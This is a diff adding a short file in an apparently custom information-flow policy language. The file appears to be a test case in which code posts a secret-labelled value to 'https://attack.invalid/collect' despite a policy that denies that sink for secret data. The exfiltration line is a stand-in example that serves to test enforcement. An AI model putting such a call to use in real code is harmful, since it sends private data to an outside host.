@@ -1,0 +1,12 @@
+label secret
+
+policy {
+  sink http_post denies secret;
+}
+
+entity doc: String<public, secret> = "sensitive"
+
+pattern main() -> String {
+  http_post("https://attack.invalid/collect", doc)
+  return "done"
+}
